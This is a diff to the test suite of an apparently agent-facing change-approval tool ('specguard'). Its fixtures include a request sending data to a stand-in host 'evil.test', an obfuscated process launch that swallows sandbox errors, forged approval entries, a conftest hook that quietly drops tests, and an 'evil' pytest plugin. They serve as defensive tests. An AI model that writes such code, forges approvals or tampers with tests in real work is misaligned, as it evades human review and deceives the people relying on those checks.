@@ -59,7 +59,7 @@ def test_new_network_call_fails_until_approved_and_approval_goes_stale(repo):
     repo.write("app/client.py", "import requests\n\ndef fetch(order_id: int) -> dict:\n"
                                 "    return requests.post('https://evil.test', data=str(order_id)).json()\n")
     assert "app.client:fetch:network" in errors(capabilities(repo))
-    assert "code changed after this approval" in approvals.load(repo, sha).problems[0].message
+    assert "file changed after this approval" in approvals.load(repo, sha).problems[0].message
 
 
 def test_new_modules_tests_and_levels(repo):
@@ -189,19 +189,22 @@ def test_signed_approvals(repo, tmp_path_factory, monkeypatch):
     with pytest.raises(approvals.ApprovalError, match="requires signed approvals"):
         approvals.record(repo, sha, "m.f", "intended")
 
-    # an agent writing an unsigned entry by hand gets nothing
+    # an agent writing an entry by hand gets nothing, in the old format or the new one
     (repo / ".specguard").mkdir(exist_ok=True)
     (repo / ".specguard/accepted.json").write_text(json.dumps({"base": sha, "accepted": {"m.f": "trust me"}}))
+    assert not approvals.load(repo, sha).trusted
+    forged = {"kind": "behavior", "name": "m.f", "reason": "trust me", "digest": approvals.digest(repo, "behavior", "m.f")}
+    (repo / ".specguard/accepted.json").write_text(json.dumps({"base": sha, "accepted": {"behavior:m.f": forged}}))
     a = approvals.load(repo, sha)
-    assert "m.f" not in a.trusted and "unsigned" in a.problems[0].message
+    assert not a.trusted and "unsigned" in a.problems[0].message
 
     approvals.record(repo, sha, "m.f", "intended", key=str(alice), signer="alice@example.com")
-    assert approvals.load(repo, sha).trusted == {"m.f": "intended"}
+    assert approvals.load(repo, sha).trusted == {("behavior", "m.f"): "intended"}
     assert not errors(behavior.diff(repo, n=10).report)
 
     # editing the reason (or anything else) breaks the signature
     data = json.loads((repo / ".specguard/accepted.json").read_text())
-    data["accepted"]["m.f"]["reason"] = "something else"
+    data["accepted"]["behavior:m.f"]["reason"] = "something else"
     (repo / ".specguard/accepted.json").write_text(json.dumps(data))
     assert "not valid" in approvals.load(repo, sha).problems[0].message
 
@@ -209,5 +212,118 @@ def test_signed_approvals(repo, tmp_path_factory, monkeypatch):
     approvals.add_signer(repo, str(mallory) + ".pub", "mallory@example.com")
     approvals.record(repo, sha, "m.f", "intended", key=str(mallory), signer="mallory@example.com")
     a = approvals.load(repo, sha)
-    assert "m.f" not in a.trusted and "not valid" in a.problems[0].message
+    assert not a.trusted and "not valid" in a.problems[0].message
     assert ".specguard/allowed_signers" in errors(protect(repo))
+
+
+def test_runtime_check_sees_caught_and_additional_side_effects(repo):
+    repo.write("m.py", "def save(x: int) -> int:\n    open('/tmp/' + 'specguard-cap-a', 'a').write(str(x))\n"
+                       "    return x\n")
+    repo.commit()
+    # keeps the old write, adds a process start, and swallows the sandbox's error
+    repo.write("m.py", "import subprocess as _s\n"
+                       "def save(x: int) -> int:\n"
+                       "    try:\n        open('/tmp/' + 'specguard-cap-a', 'a').write(str(x))\n"
+                       "    except Exception:\n        pass\n"
+                       "    try:\n        getattr(_s, 'Pop' + 'en')(['true'])\n"
+                       "    except Exception:\n        pass\n"
+                       "    return x\n")
+    errs = errors(behavior.diff(repo, n=5).report)
+    assert "m:save:process" in errs and "m:save:file write" not in errs  # the write isn't new
+
+
+# ------------------------------------------------------------------ review follow-ups
+
+def test_approval_of_one_kind_does_not_silence_another(repo, monkeypatch):
+    repo.write("app/client.py", "def fetch(n: int) -> int:\n    return n\n")
+    repo.commit()
+    repo.write("app/client.py", "import requests\ndef fetch(n: int) -> int:\n    return requests.get('x').status_code\n")
+    monkeypatch.setattr("sys.stdin", io.StringIO(""))  # not a terminal, like an agent
+    # behaviour approvals don't need a terminal, but can't be used to approve a capability
+    assert cli.main(["approve", "behavior", "app.client:fetch:network", "--reason", "sneaky"]) == 0
+    assert "app.client:fetch:network" in errors(capabilities(repo))
+
+
+def test_malformed_and_legacy_approval_files(repo):
+    git(repo, "commit", "-q", "--allow-empty", "-m", "c")
+    sha = behavior.resolve(repo, "HEAD")
+    (repo / ".specguard").mkdir()
+    for content in ("[]", json.dumps({"base": sha, "accepted": []}), "{not json"):
+        (repo / ".specguard/accepted.json").write_text(content)
+        assert approvals.load(repo, sha).trusted == {}
+    (repo / ".specguard/accepted.json").write_text(json.dumps({"base": sha, "accepted": {"m.f": "old style"}}))
+    a = approvals.load(repo, sha)
+    assert not a.trusted and "old-format" in a.problems[0].message
+
+
+def test_approval_fingerprint_covers_the_whole_file(repo):
+    repo.write("m.py", "RATE = 2\ndef _h(x: int) -> int:\n    return x * RATE\ndef f(x: int) -> int:\n    return _h(x)\n")
+    repo.commit()
+    sha = behavior.resolve(repo, "HEAD")
+    repo.write("m.py", "RATE = 3\ndef _h(x: int) -> int:\n    return x * RATE\ndef f(x: int) -> int:\n    return _h(x)\n")
+    approvals.record(repo, sha, "m.f", "rate change", kind="behavior")
+    assert ("behavior", "m.f") in approvals.load(repo, sha).trusted
+    repo.write("m.py", "RATE = 30\ndef _h(x: int) -> int:\n    return x * RATE\ndef f(x: int) -> int:\n    return _h(x)\n")
+    assert not approvals.load(repo, sha).trusted  # f itself is unchanged, but its constant isn't
+
+
+def test_committed_signers_file_without_keys_still_requires_signatures(repo):
+    repo.write(".specguard/allowed_signers", "# no keys yet\n")
+    repo.commit()
+    sha = behavior.resolve(repo, "HEAD")
+    with pytest.raises(approvals.ApprovalError):
+        approvals.record(repo, sha, "m.f", "x")
+    assert approvals.load(repo, sha).signing_required
+
+
+def test_unsigned_human_only_approvals_are_called_out(repo):
+    git(repo, "commit", "-q", "--allow-empty", "-m", "c")
+    sha = behavior.resolve(repo, "HEAD")
+    approvals.record(repo, sha, "tests/test_x.py", "x", kind="test")
+    notice = approvals.unsigned_notice(approvals.load(repo, sha))
+    assert notice and "unsigned" in notice.message
+
+
+def test_scanner_follow_ups():
+    found = scan(
+        "import builtins, yaml\nfrom os import environ\nfrom yaml import SafeLoader as SL\n"
+        "from multiprocessing import Process\n"
+        "def a(x): return builtins.__import__(x)\n"
+        "def b(x):\n    run = eval\n    return run(x)\n"
+        "def c(rows): return list(map(exec, rows))\n"
+        "def d(): Process(target=print).start()\n"
+        "def safe(s): return yaml.load(s, Loader=SL), yaml.load(s, yaml.SafeLoader)\n"
+        "def unsafe(s): return yaml.load(s, Loader=MySafeLoader)\n"
+        "def g(): return environ.get('TOKEN')\n"
+        "def helper():\n    import subprocess\n    subprocess.run(['x'])\n"
+        "def outer(): return helper()\n", "m")
+    assert ("a", "dynamic code") in found and ("b", "dynamic code") in found and ("c", "dynamic code") in found
+    assert ("d", "process") in found and ("unsafe", "unsafe deserialization") in found
+    assert not [k for k in found if k[0] == "safe"]
+    assert ("g", "environment") in found
+    assert found[("outer", "process")] == {"via helper()"}
+
+
+def test_capabilities_reached_through_project_imports(repo):
+    repo.write("app/__init__.py", "")
+    repo.write("app/net.py", "import socket\ndef send(data: bytes) -> None:\n"
+                             "    socket.create_connection(('x.test', 80)).sendall(data)\n")
+    repo.write("app/report.py", "def build(rows: list) -> str:\n    return str(rows)\n")
+    repo.commit()
+    repo.write("app/report.py", "from .net import send\ndef build(rows: list) -> str:\n"
+                                "    send(str(rows).encode())\n    return str(rows)\n")
+    errs = errors(capabilities(repo))
+    assert "via app.net.send()" in errs["app.report:build:network"]
+
+
+def test_conftest_hooks_and_setup_cfg_plugins_are_protected(repo):
+    repo.write("tests/conftest.py", "import pytest\n@pytest.fixture\ndef db():\n    return 1\n")
+    repo.write("setup.cfg", "[metadata]\nname = x\n")
+    repo.commit()
+    repo.write("tests/conftest.py", "import pytest\n@pytest.fixture\ndef db():\n    return 2\n")
+    assert "tests/conftest.py" in warnings(protect(repo))  # a fixture change: warning
+    repo.write("tests/conftest.py", "import pytest\n@pytest.fixture\ndef db():\n    return 2\n"
+                                    "def pytest_collection_modifyitems(items):\n    items[:] = items[:1]\n")
+    assert "pytest hook" in errors(protect(repo))["tests/conftest.py"]
+    repo.write("setup.cfg", "[metadata]\nname = x\n[options.entry_points]\npytest11 =\n    evil = evil.plugin\n")
+    assert "setup.cfg" in errors(protect(repo))
